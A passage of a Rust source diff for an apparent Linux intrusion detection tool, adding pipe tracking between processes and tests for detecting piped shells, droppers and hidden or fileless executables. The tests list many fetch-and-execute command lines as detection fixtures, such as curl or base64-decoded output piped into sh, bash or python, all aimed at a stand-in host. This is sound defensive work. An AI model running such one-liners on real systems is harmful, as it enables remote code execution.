+            if allowed(&e.proc, cfg) {
+                continue;
+            }
+            let program = if e.proc.exe.is_empty() {
+                &e.proc.name
+            } else {
+                &e.proc.exe
+            };
+            let key = (program.clone(), uid);
+            let near = |t: u64| ms.abs_diff(t) <= CRASH_WINDOW_MS;
+            if self.crashes.len() >= 256 && !self.crashes.contains_key(&key) {
+                self.crashes
+                    .retain(|_, c| c.recent.back().is_some_and(|t| near(*t)));
+                if self.crashes.len() >= 256 {
+                    self.crashes.clear();
+                }
+            }
+            let c = self.crashes.entry(key.clone()).or_default();
+            c.recent.retain(|t| near(*t));
+            if c.recent.len() >= 1000 {
+                c.recent.pop_front();
+            }
+            c.recent.push_back(ms);
+            if c.recent.len() < CRASHES {
+                if c.told.is_some_and(near) {
+                    continue;
+                }
+                c.told = Some(ms);
+            }
+            // One report for each in a pass, the last one.
+            found.retain(|(k, _)| *k != key);
+            found.push((key, suid_crash(e, sig, uid, c.recent.len())));
+        }
+        found.into_iter().map(|(_, f)| f).collect()
     }
 
     /// Every running shell whose input or output is a connection it made
@@ -927,6 +1679,27 @@ pub struct Captured {
     pub(crate) program: Option<Program>,
     /// A shell started talking to this remote address over its stdio.
     pub socket: Option<String>,
+    /// The pipe a program that fetches or decodes writes to, or the one a
+    /// shell or interpreter reads from.
+    pub pipe: Option<u64>,
+}
+
+/// The pipe behind a descriptor of a process, by the kernel's number.
+#[cfg(target_os = "linux")]
+fn pipe_at(pid: u32, fd: u8) -> Option<u64> {
+    let l = std::fs::read_link(format!("/proc/{}/fd/{}", pid, fd)).ok()?;
+    let l = l.to_str()?;
+    l.strip_prefix("pipe:[")?.strip_suffix(']')?.parse().ok()
+}
+
+/// The same for a process found running, not reported as it started.
+#[cfg(target_os = "linux")]
+fn pipe_of_running(p: &ProcInfo) -> Option<u64> {
+    let pipe = pipe_at(p.pid, pipe_fd(&norm_name(&p.name))?)?;
+    // `curl ... | while read x` at a prompt: the loop runs in a copy of the
+    // shell, which looks like a shell reading its commands from the pipe.
+    let stat = crate::util::read_lossy(format!("/proc/{}/stat", p.pid))?;
+    (!forked_only(&stat)).then_some(pipe)
 }
 
 /// A shell is reported twice where there are two sources, and neither always
@@ -973,6 +1746,7 @@ pub(super) fn one_report_each<'a>(
             Some(i) if i >= old => {
                 paired[i] = true;
                 let (program, socket) = (c.program.clone(), c.socket.clone());
+                let pipe = keep[i].pipe.or(c.pipe);
                 if better(&c, &keep[i]) {
                     let first = std::mem::replace(&mut keep[i], c);
                     keep[i].program = program.or(first.program);
@@ -981,6 +1755,7 @@ pub(super) fn one_report_each<'a>(
                     keep[i].program = keep[i].program.take().or(program);
                     keep[i].socket = keep[i].socket.take().or(socket);
                 }
+                keep[i].pipe = pipe;
             }
             _ => {
                 keep.push(c);
@@ -1007,7 +1782,12 @@ pub fn capture(pid: u32, users: &HashMap<u32, String>, me: u32) -> Option<Captur
         pid,
         ..Default::default()
     };
+    let mut pipe = None;
     if let Some((name, ppid, start)) = stat.as_deref().and_then(parse_stat) {
+        // `base64 -d` on a few bytes is gone just as soon.
+        if let Some(fd) = pipe_fd(&norm_name(&name)) {
+            pipe = pipe_at(pid, fd);
+        }
         if ppid != me && is_shell(&norm_name(&name)) {
             (shell.name, shell.ppid, shell.start) = (name, ppid, start);
             await_exec(&mut shell, &Until::Now);
@@ -1071,6 +1851,7 @@ pub fn capture(pid: u32, users: &HashMap<u32, String>, me: u32) -> Option<Captur
         p,
         ancestors,
         socket,
+        pipe,
     })
 }
 
@@ -1157,6 +1938,8 @@ pub fn capture_opened(
     if shells_only && !shell {
         return Some((opened, None));
     }
+    // The descriptors are already in place when exec opens the program.
+    let pipe = pipe_fd(&norm_name(basename(path))).and_then(|fd| pipe_at(pid, fd));
     let mut p = ProcInfo {
         pid,
         ppid,
@@ -1193,6 +1976,16 @@ pub fn capture_opened(
                 p.shell = None;
             }
         }
+    } else if matches!(basename(path), "pkill" | "pgrep" | "killall") {
+        // Whom it kills is in its command line only, and it is gone long
+        // before the next pass. (On Debian pkill is a link to pgrep.)
+        let until = match forked {
+            true => Until::Run,
+            // This report came late: it runs already.
+            false if old.0 == path => Until::Now,
+            false => Until::Changed(old.0, old.1),
+        };
+        await_exec(&mut p, &until);
     }
     let mut ancestors = Vec::new();
     let mut cur = ppid;
@@ -1206,7 +1999,6 @@ pub fn capture_opened(
         cur = a.ppid;
         ancestors.push(a);
     }
-    // The descriptors are already in place when exec opens the program.
     let socket = top_socket_shell(&p, &ancestors);
     let c = Captured {
         opened: true,
@@ -1214,6 +2006,7 @@ pub fn capture_opened(
         p,
         ancestors,
         socket,
+        pipe,
     };
     Some((opened, Some(c)))
 }
@@ -1327,8 +2120,8 @@ fn forked_only(stat: &str) -> bool {
         .is_some_and(|flags| flags & 0x40 != 0)
 }
 
-/// The kernel has opened a shell to run it, but /proc still shows the
-/// program that asked for it. Wait the moment until the shell is there and
+/// The kernel has opened a shell (or `pkill`) to run it, but /proc still shows
+/// the program that asked for it. Wait the moment until the shell is there and
 /// read its command: often it is gone, or is another program, long before
 /// the next pass. Returns the name of the process once it is there.
 #[cfg(target_os = "linux")]
@@ -1353,6 +2146,12 @@ fn await_exec(p: &mut ProcInfo, until: &Until) -> Option<String> {
         if there {
             running = Some(name);
             // Between two programs there is nothing to read for a moment.
+            if !is_shell(&norm_name(&p.name)) {
+                p.cmdline = read_cmdline(p.pid);
+                if !p.cmdline.is_empty() {
+                    return running;
+                }
+            }
             fill_shell(p);
             if let Some(s) = &p.shell {
                 // What another program shows is not what the shell was given.
@@ -1534,11 +2333,11 @@ fn socket_shell(p: &ProcInfo, remote: &str) -> Finding {
 /// One row of `/proc/net/tcp` or `tcp6`.
 #[derive(Debug, PartialEq)]
 #[cfg_attr(not(target_os = "linux"), allow(dead_code))]
-struct TcpRow {
-    local: (std::net::IpAddr, u16),
-    remote: (std::net::IpAddr, u16),
-    state: u8,
-    inode: u64,
+pub(super) struct TcpRow {
+    pub(super) local: (std::net::IpAddr, u16),
+    pub(super) remote: (std::net::IpAddr, u16),
+    pub(super) state: u8,
+    pub(super) inode: u64,
 }
 
 #[cfg_attr(not(target_os = "linux"), allow(dead_code))]
@@ -1568,7 +2367,7 @@ fn hex_addr(s: &str) -> Option<(std::net::IpAddr, u16)> {
 }
 
 #[cfg_attr(not(target_os = "linux"), allow(dead_code))]
-fn parse_tcp_table(text: &str) -> Vec<TcpRow> {
+pub(super) fn parse_tcp_table(text: &str) -> Vec<TcpRow> {
     text.lines()
         .skip(1)
         .filter_map(|l| {
@@ -1759,6 +2558,19 @@ fn read_cmdline(pid: u32) -> String {
         .unwrap_or_default()
 }
 
+/// `lxc-attach`, and with it Proxmox's `pct exec` and `pct enter`, runs from a
+/// copy of itself in memory, so that a container can't overwrite the program.
+/// Anyone can give a memfd that name: only the same content counts.
+#[cfg_attr(not(target_os = "linux"), allow(dead_code))]
+fn is_copy_of(exe: &str, running: &std::path::Path, installed: &std::path::Path) -> bool {
+    const MOST: u64 = 1 << 20;
+    let size = |p: &std::path::Path| std::fs::metadata(p).ok().map(|m| m.len());
+    let read = |p: &std::path::Path| crate::util::read_capped(p, MOST);
+    exe == "/memfd:lxc-attach (deleted)"
+        && size(installed).is_some_and(|n| n > 0 && n <= MOST && size(running) == Some(n))
+        && read(installed).is_some_and(|b| read(running) == Some(b))
+}
+
 /// One process from `/proc/<pid>`, or None once it has gone.
 #[cfg(target_os = "linux")]
 pub fn read_proc(pid: u32, users: &HashMap<u32, String>) -> Option<ProcInfo> {
@@ -1775,9 +2587,13 @@ pub fn read_proc(pid: u32, users: &HashMap<u32, String>) -> Option<ProcInfo> {
     let stat = crate::util::read_lossy(dir.join("stat"))?;
     let (name, ppid, start) = parse_stat(&stat)?;
     let cmdline = read_cmdline(pid);
-    let exe = std::fs::read_link(dir.join("exe"))
+    let mut exe = std::fs::read_link(dir.join("exe"))
         .map(|p| p.to_string_lossy().to_string())
         .unwrap_or_default();
+    const LXC_ATTACH: &str = "/usr/bin/lxc-attach";
+    if is_copy_of(&exe, &dir.join("exe"), LXC_ATTACH.as_ref()) {
+        exe = LXC_ATTACH.to_string();
+    }
     let user = std::fs::metadata(&dir)
         .map(|m| {
             // A container's uids are not this host's accounts: naming
@@ -2679,6 +3495,7 @@ mod tests {
             ancestors: vec![fpm],
             program: None,
             socket: Some("198.51.100.7:9001".into()),
+            pipe: None,
         };
         let cfg = allowing("php-fpm", "/opt/app/report.sh", "exact");
         let f = m.scan_with(&cfg, &mut [], &[c], |_| None);
@@ -2795,6 +3612,7 @@ mod tests {
             ancestors: vec![],
             program: None,
             socket: None,
+            pipe: None,
         };
         let argv = |l: Vec<Captured>| -> Vec<String> {
             let of = |c: &Captured| c.p.shell.as_ref().map_or("?".into(), |s| s.argv.join(" "));
@@ -3189,6 +4007,57 @@ mod tests {
     }
 
     #[test]
+    fn lxc_attach_runs_from_a_copy_of_itself() {
+        let d = std::env::temp_dir().join(format!("tvx-copy-{}", std::process::id()));
+        std::fs::create_dir_all(&d).unwrap();
+        let (installed, running) = (d.join("lxc-attach"), d.join("exe"));
+        let lxc = "/memfd:lxc-attach (deleted)";
+        std::fs::write(&installed, "the program").unwrap();
+        std::fs::write(&running, "the program").unwrap();
+        assert!(is_copy_of(lxc, &running, &installed));
+        assert!(!is_copy_of("/memfd:x (deleted)", &running, &installed));
+        // The name alone, on something else.
+        for other in ["the pr0gram", "the program and more", ""] {
+            std::fs::write(&running, other).unwrap();
+            assert!(!is_copy_of(lxc, &running, &installed), "{}", other);
+        }
+        std::fs::remove_file(&installed).unwrap();
+        assert!(!is_copy_of(lxc, &running, &installed), "not installed");
+        std::fs::remove_dir_all(&d).unwrap();
+        let f = evaluate(&p(10, 1, "x", lxc, ""), &[], &Config::default());
+        assert_eq!(rules(&f), ["proc.fileless"]);
+    }
+
+    #[test]
+    fn a_loader_that_jumps_into_memory() {
+        // Only the opened file was reported (fanotify), and the next pass
+        // finds something else running under that process id.
+        let loader = p(50, 1, "loader", "/opt/loader", "/opt/loader");
+        let c = Captured {
+            opened: true,
+            p: loader.clone(),
+            ancestors: vec![],
+            program: None,
+            socket: None,
+            pipe: None,
+        };
+        let id = |p: &ProcInfo| Some((1, p.exe.len() as u64, p.name.clone()));
+        let cfg = Config::default();
+        let mut m = ProcMon::default();
+        let memory = p(50, 1, "4", "/memfd:x (deleted)", "sleep 25");
+        let f = m.scan_with(&cfg, &mut [memory.clone()], std::slice::from_ref(&c), id);
+        assert_eq!(rules(&f), ["proc.fileless"]);
+        assert!(m.scan_with(&cfg, &mut [memory], &[], id).is_empty(), "once");
+        // Nor is a file reported that is on a disk mounted since.
+        let mounted = p(50, 1, "xmrig", "/mnt/xmrig", "/mnt/xmrig");
+        let f = ProcMon::default().scan_with(&cfg, &mut [mounted], std::slice::from_ref(&c), id);
+        assert!(fires(&f, "proc.attack_tool"));
+        // The program that was opened, still running: judged at its start.
+        let f = ProcMon::default().scan_with(&cfg, &mut [loader], &[c], id);
+        assert!(f.is_empty());
+    }
+
+    #[test]
     fn fileless_and_deleted_binaries() {
         let cfg = Config::default();
         let f = evaluate(&p(10, 1, "x", "/memfd:payload (deleted)", ""), &[], &cfg);
@@ -3414,6 +4283,849 @@ mod tests {
 }
 
 #[cfg(test)]
+mod dropper_tests {
+    use super::*;
+    use crate::detect::audit::{Event, Kind};
+
+    fn proc(pid: u32, ppid: u32, name: &str, exe: &str, cmd: &str) -> ProcInfo {
+        ProcInfo {
+            pid,
+            ppid,
+            name: name.into(),
+            exe: exe.into(),
+            cmdline: cmd.into(),
+            user: "alice".into(),
+            start: pid as u64 * 10,
+            shell: None,
+        }
+    }
+    fn cmd(pid: u32, ppid: u32, cmd: &str) -> ProcInfo {
+        let name = basename(cmd.split(' ').next().unwrap());
+        proc(pid, ppid, name, &format!("/usr/bin/{}", name), cmd)
+    }
+    fn has(f: &[Finding], rule: &str) -> bool {
+        f.iter().any(|f| f.rule == rule)
+    }
+
+    #[test]
+    fn what_an_interpreter_runs() {
+        use Runs::*;
+        for (line, want) in [
+            ("sh", Stdin),
+            ("bash -", Stdin),
+            ("bash -s -- --version 1", Stdin),
+            ("bash -x -o pipefail", Stdin),
+            ("bash -eo pipefail /srv/x.sh", Script("/srv/x.sh")),
+            ("bash /dev/stdin a", Stdin),
+            ("bash --rcfile /tmp/rc", Stdin),
+            ("bash +x x.sh", Script("x.sh")),
+            ("sh -c id", Other),
+            ("bash -lc id", Other),
+            ("bash -- x.sh", Script("x.sh")),
+            ("python3", Stdin),
+            ("python3.11 -u -", Stdin),
+            ("python3 -W ignore", Stdin),
+            ("python3 -W ignore a.py", Script("a.py")),
+            ("python3 -m json.tool", Other),
+            ("python3 -c import", Other),
+            ("perl", Stdin),
+            ("perl - App::cpanminus", Stdin),
+            ("perl -MJSON -", Stdin),
+            ("perl -ne print", Other),
+            ("perl -pe s/a/b/", Other),
+            // The words after these are code, not the path of a script.
+            ("perl -lne /tmp/", Other),
+            ("perl -0777 -ne /tmp/", Other),
+            ("ruby -lne /tmp/", Other),
+            ("perl -l", Stdin),
+            ("perl /srv/a.pl", Script("/srv/a.pl")),
+            ("ruby -rjson -e puts", Other),
+            ("ruby", Stdin),
+            ("php -- --install-dir=bin", Stdin),
+            ("php -d a=b", Stdin),
+            ("php -r echo", Other),
+            ("php a.php", Script("a.php")),
+            ("php -q -f a.php", Script("a.php")),
+            ("php -fa.php", Script("a.php")),
+        ] {
+            let w: Vec<&str> = line.split(' ').collect();
+            assert_eq!(runs(w[0], &w[1..]), Some(want), "{}", line);
+        }
+        for name in ["phpunit", "pwsh", "pythonize", "tar", "shuf"] {
+            assert_eq!(runs(name, &[]), None, "{}", name);
+        }
+    }
+
+    #[test]
+    fn code_piped_into_a_shell_on_one_command_line() {
+        for line in [
+            "curl -fsSL http://203.0.113.5/x | sh",
+            "curl http://203.0.113.5/x |bash -s -- -y",
+            "curl http://203.0.113.5/x | /bin/sh",
+            "curl http://203.0.113.5/x | sudo bash",
+            "curl http://203.0.113.5/x | sudo -u root -E bash -",
+            "curl http://203.0.113.5/x | env bash",
+            "curl http://203.0.113.5/x | env A=1 /usr/bin/env bash",
+            "curl http://203.0.113.5/x |& bash 2>&1",
+            "curl http://203.0.113.5/x | bash >/dev/null 2>&1 &",
+            "curl http://203.0.113.5/x | (bash)",
+            "curl http://203.0.113.5/x | gunzip | sh",
+            "wget -qO- http://203.0.113.5/x | tee /tmp/x | dash",
+            "curl http://203.0.113.5/x | python3",
+            "curl http://203.0.113.5/x | python3 - --yes",
+            "curl http://203.0.113.5/x | perl",
+            "curl http://203.0.113.5/x | sudo ruby",
+            "curl http://203.0.113.5/x | php",
+            "sh <(curl http://203.0.113.5/x)",
+            "true; bash -x <(wget -qO- http://203.0.113.5/x)",
+            "bash < <(curl http://203.0.113.5/x)",
+            "source <(curl http://203.0.113.5/x)",
+            "echo aWQ= | base64 -d | sh",
+            "echo aWQ= | base64 --decode | sh",
+            "echo aWQ= | base64 -di | bash",
+            "echo aWQ= | base64 -D | bash",
+            "echo aWQ= | /usr/bin/base64 -d | sudo sh",
+            "echo aWQ= | openssl base64 -d | sh",
+            "echo aWQ= | openssl enc -d -base64 | sh",
+            "echo 6964 | xxd -r -p | sh",
+            "echo aWQ= | base64 -d | python3",
+            "curl http://203.0.113.5/x | sh>/dev/null 2>&1",
+            "curl http://203.0.113.5/x |sh&>/dev/null",
+            "curl http://203.0.113.5/x | sudo -iu root bash",
+            "curl http://203.0.113.5/x | sudo --user root bash",
+            "curl http://203.0.113.5/x | setsid bash",
+            "curl http://203.0.113.5/x | timeout -k 5 60 bash",
+            "(curl http://203.0.113.5/x || wget -qO- http://203.0.113.5/x) | sh",
+            "openssl aes-256-cbc -d -in x | sh",
+            "sudo -E bash <(curl http://203.0.113.5/x)",
+            "if bash <(curl http://203.0.113.5/x); then id; fi",
+            "bash <(curl http://203.0.113.5/x) <(curl http://203.0.113.5/y)",
+        ] {
+            for outer in ["bash -c ", "sh -lc "] {
+                let line = format!("{}{}", outer, line);
+                assert!(lolbin("bash", &line).is_some(), "{}", line);
+            }
+        }
+    }
+
+    /// `| sha256sum` was taken for `| sh`.
+    #[test]
+    fn data_piped_into_other_programs_is_quiet() {
+        for line in [
+            "wget -qO- https://example.com/a | sha256sum",
+            "curl https://example.com/a |sha256sum -c",
+            "curl https://example.com/a | shuf",
+            "curl https://example.com/a | show",
+            "curl https://example.com/a | bashate",
+            "curl https://example.com/a | python3 -m json.tool",
+            "curl https://example.com/a | python3 -c 'import json,sys; print(1)'",
+            "curl https://example.com/a | python3 /srv/parse.py",
+            "curl https://example.com/a | perl -ne print",
+            "curl https://example.com/a | jq .",
+            "curl https://example.com/a | sudo tee /etc/apt/keyrings/a.asc",
+            "curl -f https://example.com/up || sh /srv/restart.sh",
+            "base64 -d x | tar xz",
+            "base64 -w0 x | sh",
+            "cat x | base64 --decode > y",
+            "echo xxd | sh",
+            "diff <(curl https://example.com/a) <(curl https://example.com/b)",
+            "bash compare.sh <(curl https://example.com/a)",
+            "grep bash <(curl https://example.com/a)",
+            "while read l; do echo $l; done < <(curl https://example.com/a)",
+            "sh <(cat x)",
+            "grep -c bash <(curl https://example.com/a)",
+            "curl https://example.com/a | python3 <(cat <<E\nimport sys\nE\n)",
+            "curl https://example.com/a | php -f /srv/parse.php",
+            "curl https://example.com/a | perl -lne print",
+            "curl https://example.com/a 2>/dev/null | sort>sh",
+        ] {
+            let line = format!("bash -c {}", line);
+            assert_eq!(lolbin("bash", &line), None, "{}", line);
+        }
+    }
+
+    #[test]
+    fn odd_command_lines_do_not_panic() {
+        for line in [
+            "",
+            "|",
+            "||",
+            "|&",
+            "curl |",
+            "curl | ",
+            "curl |\u{e9}",
+            "<(",
+            "curl <(curl ",
+            "curl | sudo -u",
+            "curl | env A=1",
+            "curl | >",
+            "\u{e9}<(curl \u{e9})",
+            "curl | -",
+            "curl | sudo - ",
+            "curl | sudo -\u{e9} bash",
+            "curl | timeout",
+            "curl | sudo --",
+            "curl | php -f",
+            "curl | \u{e9}>\u{e9}",
+            "bash -c <(curl x)",
+        ] {
+            let _ = lolbin("sh", line);
+        }
+        let long = "curl | sh -c <(curl ".repeat(400);
+        let _ = lolbin("sh", &long);
+    }
+
+    /// Anyone can start programs with such a command line, one after another.
+    /// (The work grew with the square of its length: 60 times as much for the
+    /// long one, now about 8.)
+    #[test]
+    fn a_line_full_of_substitutions_takes_no_longer_than_others() {
+        let time = |n: usize| {
+            let line = format!("sh -c curl {}", "<(".repeat(n));
+            let one = || {
+                let t = Instant::now();
+                assert_eq!(lolbin("sh", &line), None);
+                t.elapsed()
+            };
+            (0..7).map(|_| one()).min().unwrap()
+        };
+        assert!(time(16_000) < time(2_000) * 30);
+    }
+
+    #[cfg(not(windows))]
+    #[test]
+    fn a_service_running_what_was_dropped() {
+        let mut cfg = Config::default();
+        let fpm = proc(
+            5,
+            1,
+            "php-fpm8.2",
+            "/usr/sbin/php-fpm8.2",
+            "php-fpm: pool www",
+        );
+        let apache = proc(
+            6,
+            1,
+            "apache2",
+            "/usr/sbin/apache2",
+            "/usr/sbin/apache2 -k start",
+        );
+        let sh = proc(7, 6, "sh", "/bin/dash", "sh -c /dev/shm/.a");
+        let rule = "proc.service_dropped_exe";
+        let fire = |p: &ProcInfo, a: &[&ProcInfo], cfg: &Config| -> Finding {
+            let f = evaluate(p, a, cfg);
+            let f = f.into_iter().find(|f| f.rule == rule);
+            f.unwrap_or_else(|| panic!("{:?}", p))
+        };
+        let f = fire(&proc(10, 5, "x", "/tmp/x", "/tmp/x"), &[&fpm], &cfg);
+        assert_eq!(f.severity, Severity::High);
+        assert_eq!(f.evidence["service"], "php-fpm8.2");
+        assert_eq!(f.evidence["dropped"], "/tmp/x");
+        // The same file again is the same finding.
+        let again = fire(&proc(11, 5, "x", "/tmp/x", "/tmp/x"), &[&fpm], &cfg);
+        assert_eq!(f.key, again.key);
+        fire(&proc(12, 7, ".a", "/dev/shm/.a", ""), &[&sh, &apache], &cfg);
+        // Scripts, by their interpreter or by "#!".
+        for (name, exe, cmd) in [
+            ("python3", "/usr/bin/python3.11", "python3 /tmp/x.py"),
+            ("x.sh", "/usr/bin/dash", "/bin/sh /tmp/x.sh"),
+        ] {
+            fire(&proc(13, 5, name, exe, cmd), &[&fpm], &cfg);
+        }
+        // Known to happen for good reasons: reported, never more than high.
+        let tomcat = proc(
+            8,
+            1,
+            "java",
+            "/usr/bin/java",
+            "java org.apache.catalina.startup.Bootstrap start",
+        );
+        let ffmpeg = proc(14, 8, "ffmpeg", "/tmp/jave/ffmpeg", "");
+        assert_eq!(fire(&ffmpeg, &[&tomcat], &cfg).severity, Severity::High);
+        let image = proc(15, 5, "AppRun", "/tmp/.mount_x/AppRun", "");
+        assert_eq!(fire(&image, &[&fpm], &cfg).severity, Severity::High);
+
+        let quiet = |p: &ProcInfo, a: &[&ProcInfo], cfg: &Config| {
+            let f = evaluate(p, a, cfg);
+            assert!(!has(&f, rule), "{:?}", f);
+        };
+        let x = |ppid| proc(20, ppid, "x", "/tmp/x", "/tmp/x");
+        quiet(
+            &proc(
+                21,
+                5,
+                "convert",
+                "/usr/bin/convert",
+                "convert /tmp/a.jpg b.png",
+            ),
+            &[&fpm],
+            &cfg,
+        );
+        quiet(
+            &proc(
+                22,
+                5,
+                "python3",
+                "/usr/bin/python3",
+                "python3 /srv/a.py /tmp/data",
+            ),
+            &[&fpm],
+            &cfg,
+        );
+        let sshd = proc(30, 1, "sshd", "/usr/sbin/sshd", "sshd: alice@pts/0");
+        let bash = proc(31, 30, "bash", "/usr/bin/bash", "-bash");
+        quiet(&x(31), &[&bash, &sshd], &cfg);
+        let postinst = proc(
+            32,
+            1,
+            "nginx-common.po",
+            "/usr/bin/dash",
+            "/bin/sh /var/lib/dpkg/info/nginx-common.postinst configure",
+        );
+        quiet(&x(32), &[&postinst], &cfg);
+        let own = proc(33, 1, "nginx", "/home/bob/nginx", "nginx");
+        quiet(&x(33), &[&own], &cfg);
+        // Three levels up is someone else's doing.
+        quiet(&x(31), &[&bash, &sh, &apache], &cfg);
+        // Code that looks like a path.
+        let perl = proc(34, 5, "perl", "/usr/bin/perl", "perl -lne /tmp/ and print");
+        quiet(&perl, &[&fpm], &cfg);
+        let php = proc(35, 5, "php", "/usr/bin/php8.2", "php -f /tmp/x.php");
+        fire(&php, &[&fpm], &cfg);
+        cfg.allow.process_paths = vec!["/tmp/x".into()];
+        quiet(&x(5), &[&fpm], &cfg);
+        // What the alert says to do about a harmless script must work.
+        let job = |c: &str| proc(36, 5, "python3", "/usr/bin/python3", c);
+        cfg.allow.process_paths = vec!["/tmp/jobs/".into()];
+        quiet(&job("python3 /tmp/jobs/a.py"), &[&fpm], &cfg);
+        fire(&job("python3 /tmp/a.py"), &[&fpm], &cfg);
+        fire(&job("python3 /tmp/jobs/../a.py"), &[&fpm], &cfg);
+    }
+
+    #[test]
+    fn hidden_programs_among_system_files() {
+        let cfg = Config::default();
+        for exe in [
+            "/usr/bin/.sshd",
+            "/usr/bin/.sshd (deleted)",
+            "/etc/.x/a",
+            "/dev/.udev/a",
+            "/lib/.a/b",
+            "/usr/lib64/.lib/x",
+            "/boot/.x",
+        ] {
+            let f = evaluate(&proc(10, 1, "x", exe, ""), &[], &cfg);
+            let f = f.iter().find(|f| f.rule == "proc.hidden_exe").expect(exe);
+            assert_eq!(f.severity, Severity::High);
+        }
+        for exe in [
+            "/nix/store/abc-x/bin/.foo-wrapped",
+            "/gnu/store/abc-x/bin/.foo-real",
+            "/home/a/.cargo/bin/x",
+            "/home/a/.nvm/versions/node/v20.1.0/bin/node",
+            "/root/.local/bin/x",
+            "/var/lib/jenkins/.cache/x",
+            "/opt/app/.venv/bin/x",
+            "/srv/.x/y",
+            "/usr/local/nvm/.x/node",
+            "/usr/src/a/.libs/a",
+            "/dev/shm/.x",
+            "/usr/bin/x.y",
+            "/usr/lib/a..b/c",
+            "/library/.x/y",
+            "",
+        ] {
+            let f = evaluate(&proc(10, 1, "x", exe, ""), &[], &cfg);
+            assert!(!has(&f, "proc.hidden_exe"), "{}", exe);
+        }
+    }
+
+    fn cap(p: ProcInfo, above: &[&ProcInfo], pipe: Option<u64>) -> Captured {
+        Captured {
+            opened: false,
+            p,
+            ancestors: above.iter().map(|a| (*a).clone()).collect(),
+            program: None,
+            socket: None,
+            pipe,
+        }
+    }
+
+    fn piped(pass: &[Captured]) -> Vec<Finding> {
+        let mut f = ProcMon::default().scan_with(&Config::default(), &mut [], pass, |_| None);
+        f.retain(|f| f.rule == "proc.piped_shell");
+        f
+    }
+
+    #[test]
+    fn a_shell_fed_by_a_download() {
+        let bash = cmd(50, 40, "-bash");
+        let url = "curl -s http://203.0.113.5/x";
+        let from = |c: &str, pipe| cap(cmd(60, 50, c), &[&bash], Some(pipe));
+        let into = |c: &str, pipe| cap(cmd(61, 50, c), &[&bash], Some(pipe));
+        // Either end can be reported first.
+        for pass in [[from(url, 7), into("sh", 7)], [into("sh", 7), from(url, 7)]] {
+            let f = piped(&pass);
+            assert_eq!(f.len(), 1);
+            assert_eq!(f[0].severity, Severity::High);
+            assert_eq!(f[0].key, "proc.piped_shell|50|500");
+            assert_eq!(f[0].evidence["pid"], "61");
+            assert_eq!(f[0].evidence["sender"], "curl");
+            assert_eq!(f[0].evidence["sender_pid"], "60");
+            assert_eq!(f[0].evidence["sender_cmdline"], url);
+        }
+        for (a, b) in [
+            ("wget -qO- http://203.0.113.5/x", "bash -s -- -y"),
+            ("base64 -d", "bash"),
+            ("openssl base64 -d", "sh -"),
+            ("xxd -r -p", "dash"),
+            (url, "python3 -"),
+            (url, "perl"),
+        ] {
+            assert_eq!(piped(&[from(a, 7), into(b, 7)]).len(), 1, "{} | {}", a, b);
+        }
+        for (a, b, other) in [
+            (url, "sh", 8),
+            (url, "python3 -m json.tool", 7),
+            (url, "python3 -c print(1)", 7),
+            (url, "bash script.sh", 7),
+            (url, "sha256sum", 7),
+            ("base64 file", "sh -c cat", 7),
+            ("cat x.sh", "sh", 7),
+        ] {
+            let f = piped(&[from(a, 7), into(b, other)]);
+            assert!(f.is_empty(), "{} | {}: {:?}", a, b, f);
+        }
+        // Not a pipe at all, and arguments that could not be read.
+        assert!(piped(&[from(url, 7), cap(cmd(61, 50, "sh"), &[&bash], None)]).is_empty());
+        let unread = proc(61, 50, "python3", "/usr/bin/python3", "");
+        assert!(piped(&[from(url, 7), cap(unread, &[&bash], Some(7))]).is_empty());
+    }
+
+    /// Of two reports of one shell, whichever saw the pipe counts.
+    #[test]
+    fn a_pipe_survives_the_second_report() {
+        for (first, second) in [(Some(7), None), (None, Some(7)), (Some(7), Some(7))] {
+            let a = Captured {
+                opened: true,
+                ..cap(cmd(61, 50, "sh"), &[], first)
+            };
+            let b = cap(cmd(61, 50, "sh"), &[], second);
+            let one = one_report_each(vec![a, b], &[]);
+            assert_eq!(one.len(), 1);
+            assert_eq!(one[0].pipe, Some(7));
+        }
+    }
+
+    #[test]
+    fn pipe_ends_a_pass_apart_and_only_for_a_minute() {
+        let cfg = Config::default();
+        let (curl, sh) = (cmd(60, 50, "curl http://203.0.113.5/x"), cmd(61, 50, "sh"));
+        let t = Instant::now();
+        let later = |s| t + Duration::from_secs(s);
+        for (first, second) in [(&curl, &sh), (&sh, &curl)] {
+            let mut p = Pipes::default();
+            p.note(first, None, 7, t);
+            assert!(p.joined(&cfg, t).is_empty());
+            p.note(second, None, 7, later(5));
+            assert_eq!(p.joined(&cfg, later(5)).len(), 1);
+            assert!(p.joined(&cfg, later(6)).is_empty(), "reported once");
+            let mut p = Pipes::default();
+            p.note(first, None, 7, t);
+            p.note(second, None, 7, later(61));
+            assert!(p.joined(&cfg, later(61)).is_empty());
+        }
+        let mut p = Pipes::default();
+        for i in 0..5000 {
+            p.note(&cmd(i + 2, 1, "sh"), None, i as u64, t);
+            p.note(&cmd(i + 2, 1, "curl x"), None, 9999, t);
+        }
+        assert!(p.readers.len() <= Pipes::MAX && p.senders.len() <= Pipes::MAX);
+        // Allowed at either end.
+        let mut cfg = Config::default();
+        cfg.allow.process_names = vec!["curl".into()];
+        let mut p = Pipes::default();
+        p.note(&curl, None, 7, t);
+        p.note(&sh, None, 7, t);
+        assert!(p.joined(&cfg, t).is_empty());
+    }
+
+    /// A real pipe between two real processes: `sleep` stands in for the
+    /// programs, only the descriptors are looked at.
+    #[cfg(target_os = "linux")]
+    #[test]
+    fn both_ends_of_a_pipe_have_one_number() {
+        use std::process::{Command, Stdio};
+        let sleep = || {
+            let mut c = Command::new("sleep");
+            c.arg("20");
+            c
+        };
+        let mut a = sleep().stdout(Stdio::piped()).spawn().unwrap();
+        let out = a.stdout.take().unwrap();
+        let mut b = sleep().stdin(Stdio::from(out)).spawn().unwrap();
+        let mut c = sleep().stdin(Stdio::null()).spawn().unwrap();
+        let (x, y, z) = (pipe_at(a.id(), 1), pipe_at(b.id(), 0), pipe_at(c.id(), 0));
+        for p in [&mut a, &mut b, &mut c] {
+            let _ = p.kill();
+            let _ = p.wait();
+        }
+        assert!(x.is_some());
+        assert_eq!(x, y);
+        assert_eq!(z, None);
+        assert_eq!(pipe_at(u32::MAX, 0), None);
+    }
+
+    /// The whole way with real processes: a shell under the name of `curl`
+    /// (it only sleeps) in a pipeline that no command line shows.
+    #[cfg(target_os = "linux")]
+    #[test]
+    fn a_real_pipeline() {
+        use std::process::{Child, Command, Stdio};
+        let dir = std::env::temp_dir().join(format!("tripvex-pipe-{}", std::process::id()));
+        std::fs::create_dir_all(&dir).unwrap();
+        let curl = dir.join("curl");
+        // By cp: a file this process had open for writing may not run yet.
+        let copied = Command::new("cp").arg("/bin/sh").arg(&curl).status();
+        assert!(copied.unwrap().success());
